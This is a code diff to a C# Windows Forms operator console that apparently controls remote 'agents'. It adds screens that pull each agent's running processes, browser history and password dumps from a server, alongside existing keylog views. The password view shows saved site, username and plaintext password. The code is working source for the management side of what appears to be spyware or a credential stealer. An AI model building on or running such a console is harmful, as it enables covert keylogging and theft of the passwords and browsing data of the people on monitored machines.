@@ -1,4 +1,5 @@
 using Crypto;
+using Google.Protobuf;
 using Google.Protobuf.WellKnownTypes;
 using Microsoft.VisualBasic;
 using Network;
@@ -529,9 +530,12 @@ namespace ServerGUIManagement
         }
         private void SetUpMessageSpliterPanel(string MessageType)
         {
+            AgentMessageSpliter_ListBox.Items.Clear();
             switch (MessageType)
             {
                 case "Messages":
+                    AgentMessageSpliter_Label_2.Text = "Condition : ";
+                    AgentMessageSpliter_Label_3.Text = "Received Time : ";
                     AgentMessageSpliter_Label_MessageType.Text = "Messages";
                     net.SendEncryptedStringToServer("GIVE_ALL" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + "MESSAGES");
                     int size = int.Parse(net.ReceiveDecryptedMessageToString());
@@ -580,6 +584,8 @@ namespace ServerGUIManagement
                     }
                     break;
                 case "KeyLog":
+                    AgentMessageSpliter_Label_2.Text = "Condition : ";
+                    AgentMessageSpliter_Label_3.Text = "Received Time : ";
                     AgentMessageSpliter_Label_MessageType.Text = "Key Log Interval";
                     net.SendEncryptedStringToServer("GIVE_ALL" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + "KEYLOG");
                     size = int.Parse(net.ReceiveDecryptedMessageToString());
@@ -627,6 +633,158 @@ namespace ServerGUIManagement
 
                     }
                     break;
+                case "Process":
+                    AgentMessageSpliter_Label_2.Text = "ProcessName : ";
+                    AgentMessageSpliter_Label_3.Text = "WorkingTime : ";
+                    AgentMessageSpliter_Label_MessageType.Text = "";
+                    net.SendEncryptedStringToServer("GIVE_ALL" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + "PROCESS");
+                    size = int.Parse(net.ReceiveDecryptedMessageToString());
+                    received = net.ReceiveDecryptedMessageToBytes(size);
+                    AgentMultipleProcessInfoo infooo = new AgentMultipleProcessInfoo(received);
+                    DisplayMessagesListOnMessageSpliterPanel(infooo);
+                    var processes = infooo.GetList();
+                    AgentMessageSpliter_ListBox.DoubleClick += (sender, e) =>
+                    {
+                        ListBox list = (ListBox)sender;
+                        if (list.SelectedItem != null)
+                        {
+                            string ID = betweenStrings(list.SelectedItem.ToString(), "ID: ", " ");
+                            var message = processes.Find(x => x.GetID() == ID);
+                            DisplayMessageOnMessageSpliterPanel(message);
+                        }
+                    };
+                    AgentMessageSpliter_ListBox.KeyUp += (sender, e) =>
+                    {
+                        ListBox list = (ListBox)sender;
+                        if (list.SelectedItem != null)
+                        {
+                            string ID = betweenStrings(list.SelectedItem.ToString(), "ID: ", " ");
+                            var message = processes.Find(x => x.GetID() == ID);
+                            DisplayMessageOnMessageSpliterPanel(message);
+                        }
+                    };
+                    AgentMessageSpliter_ListBox.KeyDown += (sender, e) =>
+                    {
+                        ListBox list = (ListBox)sender;
+                        if (list.SelectedItem != null)
+                        {
+                            string ID = betweenStrings(list.SelectedItem.ToString(), "ID: ", " ");
+                            var message = processes.Find(x => x.GetID() == ID);
+                            DisplayMessageOnMessageSpliterPanel(message);
+                        }
+                    };
+                    try
+                    {
+                        var firstMessage = processes.First();
+                        DisplayMessageOnMessageSpliterPanel(firstMessage.GetID(), firstMessage.GetProcessName(), $"{firstMessage.GetWorkingTime()}", "");
+                    }
+                    catch
+                    {
+
+                    }
+                    break;
+                case "HistoryDump":
+                    AgentMessageSpliter_Label_2.Text = "Condition : ";
+                    AgentMessageSpliter_Label_3.Text = "Received Time : ";
+                    AgentMessageSpliter_Label_MessageType.Text = "History Dump Output";
+                    net.SendEncryptedStringToServer("GIVE_ALL" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + "HISTORYDUMP");
+                    size = int.Parse(net.ReceiveDecryptedMessageToString());
+                    received = net.ReceiveDecryptedMessageToBytes(size);
+                    AgentMultipleHistoryDumpo infoooo = new AgentMultipleHistoryDumpo(received);
+                    DisplayMessagesListOnMessageSpliterPanel(infoooo);
+                    var historydumps = infoooo.GetList();
+                    AgentMessageSpliter_ListBox.DoubleClick += (sender, e) =>
+                    {
+                        ListBox list = (ListBox)sender;
+                        if (list.SelectedItem != null)
+                        {
+                            string ID = betweenStrings(list.SelectedItem.ToString(), "ID: ", " ");
+                            var message = historydumps.Find(x => x.GetID() == ID);
+                            DisplayMessageOnMessageSpliterPanel(message);
+                        }
+                    };
+                    AgentMessageSpliter_ListBox.KeyUp += (sender, e) =>
+                    {
+                        ListBox list = (ListBox)sender;
+                        if (list.SelectedItem != null)
+                        {
+                            string ID = betweenStrings(list.SelectedItem.ToString(), "ID: ", " ");
+                            var message = historydumps.Find(x => x.GetID() == ID);
+                            DisplayMessageOnMessageSpliterPanel(message);
+                        }
+                    };
+                    AgentMessageSpliter_ListBox.KeyDown += (sender, e) =>
+                    {
+                        ListBox list = (ListBox)sender;
+                        if (list.SelectedItem != null)
+                        {
+                            string ID = betweenStrings(list.SelectedItem.ToString(), "ID: ", " ");
+                            var message = historydumps.Find(x => x.GetID() == ID);
+                            DisplayMessageOnMessageSpliterPanel(message);
+                        }
+                    };
+                    try
+                    {
+                        var firstMessage = historydumps.First();
+                        DisplayMessageOnMessageSpliterPanel(firstMessage.GetID(), firstMessage.GetCondition(), firstMessage.GetTimestamp().ToDateTime(), "Profile : " + firstMessage.GetProfile() + "\n" + "Browser : " + firstMessage.GetBrowser() + "\n" + "Site : " + firstMessage.GetSite());
+                    }
+                    catch
+                    {
+
+                    }
+                    break;
+                case "PasswordDump":
+                    AgentMessageSpliter_Label_2.Text = "";
+                    AgentMessageSpliter_Label_3.Text = "";
+                    AgentMessageSpliter_Label_Condition.Text = "";
+                    AgentMessageSpliter_Label_ReceivedTime.Text = "";
+                    AgentMessageSpliter_Label_MessageType.Text = "Password Dump Output";
+                    net.SendEncryptedStringToServer("GIVE_ALL" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + "PASSWORDDUMP");
+                    size = int.Parse(net.ReceiveDecryptedMessageToString());
+                    received = net.ReceiveDecryptedMessageToBytes(size);
+                    AgentMultiplePasswordDumpo infooooo = new AgentMultiplePasswordDumpo(received);
+                    DisplayMessagesListOnMessageSpliterPanel(infooooo);
+                    var passworddumps = infooooo.GetList();
+                    AgentMessageSpliter_ListBox.DoubleClick += (sender, e) =>
+                    {
+                        ListBox list = (ListBox)sender;
+                        if (list.SelectedItem != null)
+                        {
+                            string ID = betweenStrings(list.SelectedItem.ToString(), "ID: ", " ");
+                            var message = passworddumps.Find(x => x.GetID() == ID);
+                            DisplayMessageOnMessageSpliterPanel(message);
+                        }
+                    };
+                    AgentMessageSpliter_ListBox.KeyUp += (sender, e) =>
+                    {
+                        ListBox list = (ListBox)sender;
+                        if (list.SelectedItem != null)
+                        {
+                            string ID = betweenStrings(list.SelectedItem.ToString(), "ID: ", " ");
+                            var message = passworddumps.Find(x => x.GetID() == ID);
+                            DisplayMessageOnMessageSpliterPanel(message);
+                        }
+                    };
+                    AgentMessageSpliter_ListBox.KeyDown += (sender, e) =>
+                    {
+                        ListBox list = (ListBox)sender;
+                        if (list.SelectedItem != null)
+                        {
+                            string ID = betweenStrings(list.SelectedItem.ToString(), "ID: ", " ");
+                            var message = passworddumps.Find(x => x.GetID() == ID);
+                            DisplayMessageOnMessageSpliterPanel(message);
+                        }
+                    };
+                    try
+                    {
+                        var firstMessage = passworddumps.First();
+                        DisplayMessageOnMessageSpliterPanel(firstMessage.GetID(), "", "", "Site: " + firstMessage.GetSite() + "\n" + "Username: " + firstMessage.GetUsername() + "\n" + "Password: " + firstMessage.GetPassword());
+                    }
+                    catch
+                    {
+
+                    }
+                    break;
             }
         }
         private void DisplayMessagesListOnMessageSpliterPanel(AgentMultipleMessagess messagess)
@@ -643,6 +801,30 @@ namespace ServerGUIManagement
                 AgentMessageSpliter_ListBox.Items.Add(Message.ToString());
             }
         }
+        private void DisplayMessagesListOnMessageSpliterPanel(AgentMultipleProcessInfoo messagess)
+        {
+            foreach (var Message in messagess.GetList())
+            {
+                AgentMessageSpliter_ListBox.Items.Add(Message.ToString());
+            }
+        }
+
+        private void DisplayMessagesListOnMessageSpliterPanel(AgentMultipleHistoryDumpo messagess)
+        {
+            foreach (var Message in messagess.GetList())
+            {
+                AgentMessageSpliter_ListBox.Items.Add(Message.ToString());
+            }
+        }
+
+        private void DisplayMessagesListOnMessageSpliterPanel(AgentMultiplePasswordDumpo messagess)
+        {
+            foreach (var Message in messagess.GetList())
+            {
+                AgentMessageSpliter_ListBox.Items.Add(Message.ToString());
+            }
+        }
+
         private void DisplayMessageOnMessageSpliterPanel(AgentSingleMessagee messagee)
         {
             DisplayMessageOnMessageSpliterPanel(messagee.GetID(), messagee.GetCondition(), messagee.GetTimestamp().ToDateTime(), messagee.GetMessage());
@@ -651,11 +833,30 @@ namespace ServerGUIManagement
         {
             DisplayMessageOnMessageSpliterPanel(messagee.GetID(), messagee.GetCondition(), messagee.GetTimestamp().ToDateTime(), messagee.GetKeyInterval());
         }
+        private void DisplayMessageOnMessageSpliterPanel(AgentSinglePasswordDumpo messagee)
+        {
+            DisplayMessageOnMessageSpliterPanel(messagee.GetID(), "", "", "Site: " + messagee.GetSite() + "\n" + "Username: " + messagee.GetUsername() + "\n" + "Password: " + messagee.GetPassword());
+        }
+        private void DisplayMessageOnMessageSpliterPanel(AgentSingleHistoryDumpo messagee)
+        {
+            DisplayMessageOnMessageSpliterPanel(messagee.GetID(), messagee.GetCondition(), messagee.GetTimestamp().ToDateTime(), "Profile : " + messagee.GetProfile() + "\n" + "Browser : " + messagee.GetBrowser() + "\n" + "Site : " + messagee.GetSite());
+        }
+        private void DisplayMessageOnMessageSpliterPanel(AgentSingleProcessInfoo messagee)
+        {
+            DisplayMessageOnMessageSpliterPanel(messagee.GetID(), messagee.GetProcessName(), $"{messagee.GetWorkingTime()}", "");
+        }
         private void DisplayMessageOnMessageSpliterPanel(string ID, string condition, DateTime time, string message)
         {
             AgentMessageSpliter_Label_ID.Text = ID;
             AgentMessageSpliter_Label_Condition.Text = condition;
             AgentMessageSpliter_Label_ReceivedTime.Text = time.ToLocalTime().ToString();
+            AgentMessageSpliter_RichTextBox_Message.Text = message;
+        }
+        private void DisplayMessageOnMessageSpliterPanel(string ID, string condition, string time, string message)
+        {
+            AgentMessageSpliter_Label_ID.Text = ID;
+            AgentMessageSpliter_Label_Condition.Text = condition;
+            AgentMessageSpliter_Label_ReceivedTime.Text = time;
             AgentMessageSpliter_RichTextBox_Message.Text = message;
         }
         private void FindAndDeleteMessageFromList(ListBox.ObjectCollection list, string ID)
@@ -703,6 +904,33 @@ namespace ServerGUIManagement
                         received = net.ReceiveDecryptedMessageToBytes(size);
                         AgentMultipleKeylogIntervalo infoo = new AgentMultipleKeylogIntervalo(received);
                         DisplayMessagesListOnMessageSpliterPanel(infoo);
+                        break;
+                    case "Process":
+                        net.SendEncryptedStringToServer("DELETE_MESSAGE" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + LastMessageSpliterType.ToUpper() + Protocol.Delimiters.Program + AgentMessageSpliter_Label_ID.Text);
+                        ClearMessageOnMessageSpliterPanel(AgentMessageSpliter_Label_ID.Text);
+                        net.SendEncryptedStringToServer("GIVE_ALL" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + LastMessageSpliterType.ToUpper());
+                        size = int.Parse(net.ReceiveDecryptedMessageToString());
+                        received = net.ReceiveDecryptedMessageToBytes(size);
+                        AgentMultipleProcessInfoo infooo = new AgentMultipleProcessInfoo(received);
+                        DisplayMessagesListOnMessageSpliterPanel(infooo);
+                        break;
+                    case "HistoryDump":
+                        net.SendEncryptedStringToServer("DELETE_MESSAGE" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + LastMessageSpliterType.ToUpper() + Protocol.Delimiters.Program + AgentMessageSpliter_Label_ID.Text);
+                        ClearMessageOnMessageSpliterPanel(AgentMessageSpliter_Label_ID.Text);
+                        net.SendEncryptedStringToServer("GIVE_ALL" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + LastMessageSpliterType.ToUpper());
+                        size = int.Parse(net.ReceiveDecryptedMessageToString());
+                        received = net.ReceiveDecryptedMessageToBytes(size);
+                        AgentMultipleHistoryDumpo infoooo = new AgentMultipleHistoryDumpo(received);
+                        DisplayMessagesListOnMessageSpliterPanel(infoooo);
+                        break;
+                    case "PasswordDump":
+                        net.SendEncryptedStringToServer("DELETE_MESSAGE" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + LastMessageSpliterType.ToUpper() + Protocol.Delimiters.Program + AgentMessageSpliter_Label_ID.Text);
+                        ClearMessageOnMessageSpliterPanel(AgentMessageSpliter_Label_ID.Text);
+                        net.SendEncryptedStringToServer("GIVE_ALL" + Protocol.Delimiters.Program + CurrentAgentID + Protocol.Delimiters.Program + LastMessageSpliterType.ToUpper());
+                        size = int.Parse(net.ReceiveDecryptedMessageToString());
+                        received = net.ReceiveDecryptedMessageToBytes(size);
+                        AgentMultiplePasswordDumpo infooooo = new AgentMultiplePasswordDumpo(received);
+                        DisplayMessagesListOnMessageSpliterPanel(infooooo);
                         break;
                 }
             }
@@ -754,9 +982,35 @@ namespace ServerGUIManagement
 
         //}
 
-        //private void AgentInfo_Button_Processes_Click(object sender, EventArgs e)
-        //{
+        private void AgentInfo_Button_Processes_Click(object sender, EventArgs e)
+        {
+            AgentMessageSpliter_GroupBox.Visible = true;
+            LastMessageSpliterType = "Process";
+            SetUpMessageSpliterPanel(LastMessageSpliterType);
+        }
 
-        //}
+        private void AgentInfo_Button_BrowserHistory_Click(object sender, EventArgs e)
+        {
+            AgentMessageSpliter_GroupBox.Visible = true;
+            LastMessageSpliterType = "HistoryDump";
+            SetUpMessageSpliterPanel(LastMessageSpliterType);
+        }
+
+        private void AgentInfo_Button_Passwords_Click(object sender, EventArgs e)
+        {
+            AgentMessageSpliter_GroupBox.Visible = true;
+            LastMessageSpliterType = "PasswordDump";
+            SetUpMessageSpliterPanel(LastMessageSpliterType);
+        }
+
+        private void AgentInfo_Button_Screenshots_Click(object sender, EventArgs e)
+        {
+
+        }
+
+        private void AgentInfo_Button_Rules_Click(object sender, EventArgs e)
+        {
+
+        }
     }
 }
